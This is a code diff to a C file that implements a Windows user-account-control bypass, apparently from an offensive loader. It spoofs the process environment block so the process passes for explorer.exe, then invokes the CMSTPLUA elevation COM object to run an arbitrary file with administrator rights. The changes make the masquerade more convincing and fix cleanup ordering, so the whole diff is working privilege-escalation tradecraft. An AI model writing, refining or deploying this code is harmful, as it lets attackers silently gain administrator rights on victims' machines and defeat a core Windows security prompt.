@@ -4,7 +4,8 @@
 #include "winapi_loader.h"
 #include <unknwn.h>
 
-STRINGW(explorer, "\\explorer.exe")
+STRINGW(explorer, "explorer")
+STRINGW(explorer_exe, "explorer.exe")
 STRINGW(moniker, "Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}")
 
 STRINGW(ole32_dll, "ole32.dll")
@@ -41,20 +42,24 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     while (windir_val[windir_val_len] != L'\0') windir_val_len++;
 
     int explorer_len = 0;
-    while (explorer[explorer_len] != L'\0') explorer_len++;
+    while (explorer_exe[explorer_len] != L'\0') explorer_len++;
 
-    int chExpl_count = windir_val_len + explorer_len + 1;
+    int chExpl_count = windir_val_len + 1 + explorer_len + 1;
     WCHAR chExpl[chExpl_count];
 
     int len = 0;
     for (int i = 0; i < windir_val_len; i++) {
-        chExpl[len++] = windir_val[i];
+        WCHAR c = windir_val[i];
+        if (i > 1 && c >= L'A' && c <= L'Z') c += 0x20;
+        chExpl[len++] = c;
     }
 
+    chExpl[len++] = L'\\';
+
     for (int j = 0; j < explorer_len; j++) {
-        chExpl[len++] = explorer[j];
+        chExpl[len++] = explorer_exe[j];
     }
-    chExpl[len] = L'\0'; 
+    chExpl[len] = L'\0';
 
     PPEB peb = (void*)__readgsqword(0x60);
 
@@ -75,7 +80,7 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     UNICODE_STRING origBaseDllName = {0};
 
     InitUnicodeString(&peb->ProcessParameters->ImagePathName, chExpl);
-    InitUnicodeString(&peb->ProcessParameters->CommandLine, chExpl);
+    InitUnicodeString(&peb->ProcessParameters->CommandLine, explorer);
 
     PLIST_ENTRY pStart = (PLIST_ENTRY)peb->Ldr->Reserved2[1]; 
 
@@ -101,7 +106,7 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
                 UNICODE_STRING* pBase = (UNICODE_STRING*)&pEntry->Reserved4[0];
                 origBaseDllName = *pBase;
                 InitUnicodeString(&pEntry->FullDllName, chExpl);
-                InitUnicodeString(pBase, explorer);
+                InitUnicodeString(pBase, explorer_exe);
             }
         }
         pCurr = pCurr->Flink;
@@ -195,8 +200,6 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     
     HRESULT hrExec = CMLuaUtil->lpVtbl->ShellExec(CMLuaUtil, wFile, pArgs, NULL, 0, nShowCmd);
 
-    CMLuaUtil->lpVtbl->Release(CMLuaUtil);
-
     peb->ProcessParameters->ImagePathName = origImagePath;
     peb->ProcessParameters->CommandLine = origCommandLine;
 
@@ -205,6 +208,8 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
         UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
         *pBase = origBaseDllName;
     }
+
+    CMLuaUtil->lpVtbl->Release(CMLuaUtil);
 
     CoUninitialize();
 
